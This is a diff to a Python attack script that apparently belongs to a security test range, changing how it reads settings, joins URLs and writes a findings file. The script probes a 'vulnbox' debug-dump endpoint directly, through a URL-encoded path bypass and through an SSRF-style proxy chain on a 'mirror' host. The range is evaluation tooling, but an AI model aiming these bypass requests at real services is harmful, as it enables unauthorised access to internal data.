@@ -36,7 +36,7 @@ CHANNEL_ENV_FALLBACK = "ASL_CHANNEL_ADDRESS"
 AGENT_ENV_NAME = "ASL_AGENT_ID"
 RUN_ENV_NAME = "ASL_RUN_ID"
 ENDPOINTS_ENV_NAME = "ASL_RANGE_ENDPOINTS"
-WORKDIR_ENV_NAME = "ASL_RANGE_WORKDIR"
+WORKDIR_ENV_NAME = "ASL_AGENT_WORKDIR"
 
 def _env(name: str, default: str = "") -> str:
     return os.environ.get(name, default)
@@ -63,7 +63,7 @@ def _workdir() -> Path:
     return p
 
 def main() -> int:
-    client = RangeClient()
+    client = RangeClient.from_env()
     endpoints = _endpoints()
     workdir = _workdir()
     seed_raw = _env(SEED_ENV_NAME, _env(CHANNEL_ENV_FALLBACK, "0"))
@@ -106,9 +106,9 @@ def main() -> int:
     # reach /debug/dump directly and via encoding/proxy chains
     vulnbox = endpoints.get("vulnbox", {}).get("url", "http://127.0.0.1:8080/")
     attempt("GET", vulnbox + "/debug/dump")
-    attempt("GET", vulnbox + "%2fdebug%2fdump")
+    attempt("GET", vulnbox + "/%2fdebug%2fdump")
     mirror = endpoints.get("mirror", {}).get("url", "http://127.0.0.1:8080/")
-    attempt("GET", mirror + "proxy?url=" + vulnbox + "/debug/dump")
+    attempt("GET", mirror + "/proxy?url=" + vulnbox + "/debug/dump")
 
 
     # ---- always print exactly one JSON line ----
@@ -117,6 +117,20 @@ def main() -> int:
         "class": ATTACK_CLASS,
         "attempted": attempted,
     }
+    findings_path = _env("ASL_RANGE_FINDINGS")
+    if findings_path:
+        findings_payload = {
+            "attack": ATTACK_ID,
+            "ok": True,
+            "findings": {"attempted": attempted},
+            "meta": {"steps": client.steps, "budget_exhausted": client.budget_exhausted},
+        }
+        try:
+            Path(findings_path).write_text(
+                json.dumps(findings_payload, indent=2, sort_keys=True), encoding="utf-8"
+            )
+        except OSError:
+            pass
     print(json.dumps(result, separators=(",", ":")))
     return 0
 
